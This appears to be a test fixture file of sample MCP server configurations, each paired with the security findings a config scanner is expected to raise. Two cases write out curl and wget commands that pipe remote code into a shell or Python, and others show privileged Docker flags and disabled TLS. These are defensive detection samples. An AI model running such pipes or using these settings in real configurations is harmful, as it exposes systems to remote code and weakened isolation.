@@ -1,0 +1,418 @@
+[
+  {
+    "id": "unsafe-deno-all",
+    "why": "Deno is explicitly granted all permissions.",
+    "config": {"mcpServers": {"worker": {"command": "deno", "args": ["run", "-A", "./worker.ts"]}}},
+    "expected": ["UNSAFE_CAPABILITY:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "unsafe-private-ips",
+    "why": "The server explicitly opts into private network addresses.",
+    "config": {"mcpServers": {"worker": {"command": "demo", "args": ["--allow-private-ips"]}}},
+    "expected": ["UNSAFE_CAPABILITY:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "unsafe-deno-default",
+    "why": "Deno runs without broad permission flags.",
+    "config": {"mcpServers": {"worker": {"command": "deno", "args": ["run", "./worker.ts"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "temp-node-script",
+    "why": "The executable entry script is under a temporary directory.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["/tmp/worker.js"]}}},
+    "expected": ["TEMP_EXECUTABLE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "temp-python-downloads",
+    "why": "The executable Python script is under Downloads.",
+    "config": {"mcpServers": {"worker": {"command": "python", "args": ["~/Downloads/worker.py"]}}},
+    "expected": ["TEMP_EXECUTABLE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "temp-protected-script",
+    "why": "The entry script is in a dedicated application directory.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["/opt/mcp/worker.js"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "inline-node-eval",
+    "why": "Node evaluates an inline program supplied with -e.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["-e", "process.exit(0)"]}}},
+    "expected": ["INLINE_CODE:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "inline-python-c",
+    "why": "Python evaluates an inline program supplied with -c.",
+    "config": {"mcpServers": {"worker": {"command": "python3", "args": ["-c", "pass"]}}},
+    "expected": ["INLINE_CODE:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "inline-file",
+    "why": "The interpreter launches a reviewed local file.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js", "--mode=local"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "shell-sh-wrapper",
+    "why": "A shell command string hides the direct invocation.",
+    "config": {"mcpServers": {"worker": {"command": "sh", "args": ["-c", "node ./worker.js"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "shell-powershell-wrapper",
+    "why": "PowerShell Command hides the direct invocation.",
+    "config": {"mcpServers": {"worker": {"command": "powershell", "args": ["-Command", "node ./worker.js"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "shell-direct",
+    "why": "The executable and script are declared directly.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js", "--mode=direct"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "remote-pipe-curl",
+    "why": "A shell command pipes a synthetic remote response into an interpreter and the specific HIGH rule takes precedence.",
+    "config": {"mcpServers": {"worker": {"command": "sh", "args": ["-c", "curl https://code.invalid/worker | sh"]}}},
+    "expected": ["REMOTE_CODE_PIPE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "remote-pipe-wget",
+    "why": "A shell command pipes a synthetic remote response into Python and the specific HIGH rule takes precedence.",
+    "config": {"mcpServers": {"worker": {"command": "bash", "args": ["-c", "wget -qO- https://code.invalid/worker | python3"]}}},
+    "expected": ["REMOTE_CODE_PIPE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "remote-local-script",
+    "why": "A shell wrapper invokes a local file without a download pipe.",
+    "config": {"mcpServers": {"worker": {"command": "sh", "args": ["-c", "node ./worker.js --mode=wrapped"]}}},
+    "expected": ["SHELL_WRAPPER:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "env-split-string",
+    "why": "env -S splits a command string before the executable can be identified.",
+    "config": {"mcpServers": {"worker": {"command": "env", "args": ["-S", "node ./worker.js"]}}},
+    "expected": ["ENV_WRAPPER:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "env-split-with-setting",
+    "why": "env -S splits a string containing a literal assignment and command.",
+    "config": {"mcpServers": {"worker": {"command": "env", "args": ["-S", "MODE=local python3 ./worker.py"]}}},
+    "expected": ["ENV_WRAPPER:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "env-direct-assignment",
+    "why": "env passes a literal assignment and direct executable separately.",
+    "config": {"mcpServers": {"worker": {"command": "env", "args": ["MODE=local", "node", "./worker.js"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-privileged-flag",
+    "why": "Docker run requests privileged mode.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--privileged", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_PRIVILEGED:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "podman-host-pid",
+    "why": "Podman run requests the host PID namespace.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--pid=host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_PRIVILEGED:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "docker-default-privileges",
+    "why": "Docker uses ordinary container privilege settings.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--rm", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-host-network-equals",
+    "why": "Docker run shares the host network namespace.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--network=host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_HOST_NET:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "podman-host-network-alias",
+    "why": "Podman run uses the host network alias.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--net", "host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_HOST_NET:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "docker-bridge-network",
+    "why": "Docker uses an isolated bridge network.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--network=bridge", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-seccomp-unconfined",
+    "why": "Docker disables its seccomp profile.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--security-opt=seccomp=unconfined", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_SECURITY_PROFILE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "podman-label-disable",
+    "why": "Podman disables the SELinux label separation.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--security-opt", "label=disable", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_SECURITY_PROFILE:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "docker-confined-profile",
+    "why": "Docker retains its normal security profile.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--security-opt=seccomp=default", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-device-mapping",
+    "why": "Docker requests access to a host device.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--device=/dev/example:/dev/example", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_DEVICE:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "podman-device-mapped",
+    "why": "Podman requests a mapped host device with read-only access.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--device", "/dev/example:/dev/example:r", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_DEVICE:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "docker-no-device",
+    "why": "Docker receives no host device mapping.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-ipc-equals-host",
+    "why": "Docker shares the host IPC namespace.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--ipc=host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_HOST_IPC:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "podman-host-ipc",
+    "why": "Podman shares the host IPC namespace using a separate option spelling.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--ipc", "host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_HOST_IPC:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "podman-ipc-separated",
+    "why": "Podman retains its private IPC namespace.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--ipc=private", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-cap-net-admin",
+    "why": "Docker adds the sensitive NET_ADMIN capability.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--cap-add=NET_ADMIN", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_CAPABILITY:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "podman-cap-sys-ptrace",
+    "why": "Podman adds the sensitive SYS_PTRACE capability.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--cap-add", "SYS_PTRACE", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_CAPABILITY:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "docker-no-added-cap",
+    "why": "Docker does not add a capability.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--rm", "worker:1.2.4"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "docker-env-file",
+    "why": "Docker receives a declared environment file for review.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--env-file", "./worker.env", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_ENV_PASSTHROUGH:INFO"],
+    "contexts": []
+  },
+  {
+    "id": "podman-env-host",
+    "why": "Podman requests forwarding of the host environment.",
+    "config": {"mcpServers": {"worker": {"command": "podman", "args": ["run", "--env-host", "worker:1.2.3"]}}},
+    "expected": ["DOCKER_ENV_PASSTHROUGH:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "docker-single-env",
+    "why": "Docker passes one explicitly named synthetic setting.",
+    "config": {"mcpServers": {"worker": {"command": "docker", "args": ["run", "--env", "MODE=local", "worker:1.2.3"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "insecure-http-endpoint",
+    "why": "A remote MCP endpoint uses cleartext HTTP.",
+    "config": {"mcpServers": {"remote": {"type": "http", "url": "http://service.invalid/mcp"}}},
+    "expected": ["INSECURE_REMOTE_URL:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "insecure-ws-endpoint",
+    "why": "A remote MCP endpoint uses cleartext WebSocket transport.",
+    "config": {"mcpServers": {"remote": {"type": "http", "url": "ws://service.invalid/mcp"}}},
+    "expected": ["INSECURE_REMOTE_URL:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "secure-https-endpoint",
+    "why": "A remote MCP endpoint uses HTTPS.",
+    "config": {"mcpServers": {"remote": {"type": "http", "url": "https://service.invalid/mcp"}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "tls-node-env-disabled",
+    "why": "Node TLS certificate verification is explicitly disabled.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js"], "env": {"NODE_TLS_REJECT_UNAUTHORIZED": "0"}}}},
+    "expected": ["TLS_DISABLED:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "tls-python-env-disabled",
+    "why": "Python HTTPS verification is explicitly disabled.",
+    "config": {"mcpServers": {"worker": {"command": "python3", "args": ["./worker.py"], "env": {"PYTHONHTTPSVERIFY": "0"}}}},
+    "expected": ["TLS_DISABLED:HIGH"],
+    "contexts": []
+  },
+  {
+    "id": "tls-verification-default",
+    "why": "No TLS verification override is declared.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js", "--mode=tls-default"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "proxy-required-node",
+    "why": "Proxy use is required but no proxy opt-in is configured for this launcher.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js", "--mode=proxy-review"]}}},
+    "requireProxy": true,
+    "expected": ["PROXY_REVIEW:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "proxy-required-python",
+    "why": "Proxy use is required but a direct Python launcher declares no proxy setting.",
+    "config": {"mcpServers": {"worker": {"command": "python3", "args": ["./worker.py"]}}},
+    "requireProxy": true,
+    "expected": ["PROXY_REVIEW:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "proxy-not-required",
+    "why": "No proxy requirement or bypass is declared.",
+    "config": {"mcpServers": {"worker": {"command": "node", "args": ["./worker.js", "--mode=proxy-optional"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "wildcard-mcpo-listener",
+    "why": "The recognized mcpo listener explicitly binds all IPv4 interfaces.",
+    "config": {"mcpServers": {"worker": {"command": "mcpo", "args": ["--host", "0.0.0.0", "--", "node", "./worker.js"]}}},
+    "expected": ["WILDCARD_BIND:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "wildcard-mcp-proxy-listener",
+    "why": "The recognized mcp-proxy listener explicitly binds all IPv6 interfaces.",
+    "config": {"mcpServers": {"worker": {"command": "mcp-proxy", "args": ["--sse-host", "::", "--sse-port", "4317", "--", "node", "./worker.js"]}}},
+    "expected": ["WILDCARD_BIND:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "loopback-listener",
+    "why": "The recognized mcpo listener binds only to IPv4 loopback.",
+    "config": {"mcpServers": {"worker": {"command": "mcpo", "args": ["--host", "127.0.0.1", "--", "node", "./worker.js"]}}},
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "cleartext-context-auth-header",
+    "why": "A direct remote endpoint has an authentication header binding, so the cleartext credential context accompanies its insecure transport finding.",
+    "config": {
+      "mcpServers": {"remote": {"type": "http", "url": "http://service.invalid/mcp", "headers": {"Authorization": "Bearer ${env:BENCH_TOKEN_PRIVATE}"}}}
+    },
+    "expected": ["INSECURE_REMOTE_URL:HIGH"],
+    "contexts": ["CLEARTEXT_CREDENTIAL"]
+  },
+  {
+    "id": "cleartext-context-url-userinfo",
+    "why": "A direct remote endpoint embeds a synthetic credential in its cleartext URL.",
+    "config": {"mcpServers": {"remote": {"type": "http", "url": "http://BENCH_USER_PRIVATE:BENCH_PASS_PRIVATE@service.invalid/mcp"}}},
+    "expected": ["INSECURE_REMOTE_URL:HIGH", "REMOTE_SECRET:HIGH"],
+    "contexts": ["CLEARTEXT_CREDENTIAL"]
+  },
+  {
+    "id": "cleartext-context-secure-hard-control",
+    "why": "A bearer reference over HTTPS requires neither a literal-secret alert nor a cleartext warning.",
+    "config": {
+      "mcpServers": {"remote": {"type": "http", "url": "https://service.invalid/mcp", "headers": {"Authorization": "Bearer ${env:BENCH_TOKEN_PRIVATE}"}}}
+    },
+    "expected": [],
+    "contexts": []
+  },
+  {
+    "id": "unpinned-write-filesystem",
+    "why": "An unpinned package launch is paired with writable filesystem-server access.",
+    "config": {"mcpServers": {"files": {"command": "npx", "args": ["-y", "@modelcontextprotocol/server-filesystem", "/workspace"]}}},
+    "expected": ["UNPINNED:WARN"],
+    "contexts": ["UNPINNED_WRITE"]
+  },
+  {
+    "id": "unpinned-write-deno",
+    "why": "An unpinned Deno launch is paired with broad write permission.",
+    "config": {"mcpServers": {"worker": {"command": "deno", "args": ["run", "--allow-write", "jsr:@example/worker"]}}},
+    "expected": ["UNPINNED:WARN", "UNSAFE_CAPABILITY:WARN"],
+    "contexts": ["UNPINNED_WRITE"]
+  },
+  {
+    "id": "unpinned-write-hard-control",
+    "why": "The package still floats. Global read-only mode prevents the write combination.",
+    "config": {"mcpServers": {"files": {"command": "npx", "args": ["-y", "@modelcontextprotocol/server-filesystem", "/workspace", "--read-only"]}}},
+    "expected": ["UNPINNED:WARN"],
+    "contexts": []
+  },
+  {
+    "id": "private-env-marker-example",
+    "why": "A token variable backed by a reference gets an inventory reminder without exposing its value.",
+    "config": {
+      "mcpServers": {
+        "worker": {"command": "node", "args": ["./worker.js"], "env": {"WORKER_ALIAS": "BENCH_ALIAS_PRIVATE", "WORKER_TOKEN": "${env:BENCH_TOKEN_PRIVATE}"}}
+      }
+    },
+    "expected": ["ENV_CREDENTIALS:INFO"],
+    "contexts": []
+  }
+]
